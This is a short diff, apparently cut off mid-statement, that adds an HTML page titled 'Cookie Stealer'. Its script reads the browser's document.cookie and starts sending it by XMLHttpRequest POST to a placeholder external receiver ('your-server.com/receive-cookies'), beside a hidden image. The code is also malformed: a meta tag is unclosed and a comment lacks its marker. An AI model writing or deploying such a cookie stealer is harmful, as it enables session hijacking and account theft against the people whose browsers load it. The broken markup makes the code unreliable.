@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0    <title>Cookie Stealer</title>
+</head>
+<body>
+    <img src="https://example.com/path/to/your/image.png" alt="Hidden Stealer" style="display:none;">
+    <script>
+        // Function to capture cookies
+        function capture() {
+            const cookies = document.cookie;
+            return cookies;
+        }
+
+        // Function to send cookies to the server
+        function sendCookies(cookies) {
+            const xhr = new XMLHttpRequest();
+            const url = 'https://your-server.com/receive-cookies'; Replace with your server URL
+            xhr.open('POST', url,
